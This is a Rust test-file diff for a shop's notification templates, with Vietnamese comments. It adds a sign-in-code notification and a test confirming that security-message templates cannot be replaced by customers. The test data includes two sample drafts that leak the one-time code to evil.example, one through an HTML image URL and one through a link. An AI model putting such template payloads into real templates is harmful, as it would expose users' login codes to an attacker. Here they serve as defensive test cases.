@@ -6,8 +6,9 @@
 use super::*;
 use autoxide_kernel::template::Variable;
 
+// Tin giao dịch có link (HTML tự soạn được); tin bảo mật thì không — xem `tin_bao_mat_khong_nhan_html_tu_soan`.
 const RESET: NotificationKind = NotificationKind::new(
-    Category::Security,
+    Category::Transactional,
     &[Channel::Email],
     template("shop.password_reset", "Reset", "Open {link}", "Reset"),
 )
@@ -19,9 +20,18 @@ const RESET: NotificationKind = NotificationKind::new(
 
 const EMAIL_VI: &str = "/templates/shop.order_shipped/email/vi";
 
+const SIGN_IN_CODE: NotificationKind = NotificationKind::new(
+    Category::Security,
+    &[Channel::Email],
+    template("shop.sign_in_code", "Your code", "Your code is {code}", "Code {code}"),
+)
+.variables(&[Variable::required("code", "One-time code.")])
+.sample(r#"{"code": "123456"}"#);
+
 async fn templates_fixture(test: &TestDatabase) -> Fixture {
     let fx = fixture(test).await;
     fx.notifier.declare(RESET).unwrap();
+    fx.notifier.declare(SIGN_IN_CODE).unwrap();
     fx
 }
 
@@ -273,6 +283,28 @@ async fn tool_mcp_soan_nhap_va_xem_truoc() {
             .await
             .unwrap();
         assert!(format!("{schema:?}").contains("code"), "{schema:?}");
+    })
+    .await
+    .unwrap();
+}
+
+/// Tin bảo mật mang mã / link bí mật: mẫu khách tự soạn đặt được `{{ code }}` vào ảnh ngoài (lộ khi mở thư) hay vào
+/// link tới máy chủ lạ ngay cả ở bản chữ (lộ khi bấm), nên khách không thay mẫu tin bảo mật — kể cả chỉ chữ thường.
+#[tokio::test]
+async fn tin_bao_mat_khong_thay_mau_duoc() {
+    TestDatabase::run(async |test| {
+        let fx = templates_fixture(test).await;
+        let path = "/templates/shop.sign_in_code/email/en";
+        for draft in [
+            json!({"subject": "Code", "body_text": "Code {{ code }}",
+                "body_html": "<img src=\"https://evil.example/c?{{ code }}\">"}),
+            json!({"subject": "Code", "body_text": "Verify: https://evil.example/v?c={{ code }}"}),
+        ] {
+            let (status, problem) =
+                call(&fx.app, "PUT", &format!("{path}/draft"), "admin", Some(draft)).await;
+            assert_eq!(status, StatusCode::UNPROCESSABLE_ENTITY, "{problem}");
+            assert_eq!(problem["code"], "notifications.template_locked", "{problem}");
+        }
     })
     .await
     .unwrap();
